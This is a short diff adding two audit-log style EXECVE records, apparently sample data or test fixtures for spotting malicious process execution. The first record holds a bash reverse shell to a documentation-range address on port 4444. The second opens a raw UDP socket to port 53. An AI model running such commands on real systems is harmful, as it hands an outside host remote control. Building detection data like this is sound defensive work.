@@ -1,0 +1,2 @@
+{"type": "EXECVE", "comm": "bash", "a0": "bash", "a1": "-c", "a2": "bash -i >& /dev/tcp/203.0.113.50/4444 0>&1", "key": "exec"}
+{"type": "EXECVE", "comm": "sh", "a0": "sh", "a1": "-c", "a2": "exec 3<>/dev/udp/198.51.100.7/53", "key": "exec"}
